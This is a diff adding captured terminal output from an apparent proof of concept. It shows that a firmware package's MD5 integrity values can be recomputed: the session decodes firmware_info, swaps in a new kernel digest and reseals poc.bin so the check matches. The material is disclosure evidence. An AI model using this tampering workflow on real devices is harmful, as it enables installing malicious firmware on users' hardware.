@@ -1,0 +1,18 @@
+$ python3 shot.py shot_3.json   (title: firmware_info: MD5 digests are the only integrity values and they are part of the package (attacker recomputes them))
+     1| $ python3 -I poc/repack.py info decode firmware_info      # substitution cipher of firmware_update
+     2| 
+     3| version=41.19.12.23
+     4| info=YSP41H0000M0199S0000N00000000000
+     5| info2=YSP46H0000M0199S0000N00000000000
+     6| kernel_name=firmware.ext2
+     7| kernel_update=1
+>>   8| kernel_md5=eea9986eb0ad56be8cf48677d2c6353b
+     9| update_bin_name=firmware_update
+    10| update_bin_md5=c11970c7b00badb9cac3847096db1fee
+    11| 
+    12| $ diff firmware_info.vendor.txt firmware_info.poc.txt     # make_poc.sh step 4
+>>  13| < kernel_md5=eea9986eb0ad56be8cf48677d2c6353b
+>>  14| > kernel_md5=a2fb90bd831b1ebd90bb8f55a85a6841
+    15| 
+    16| ## 5. seal: images/poc.bin (hard-coded password)   - make_poc.sh
+    17|   firmware_info kernel_md5=a2fb90bd831b1ebd90bb8f55a85a6841  actual md5(firmware.ext2)=a2fb90bd831b1ebd90bb8f55a85a6841  MATCH
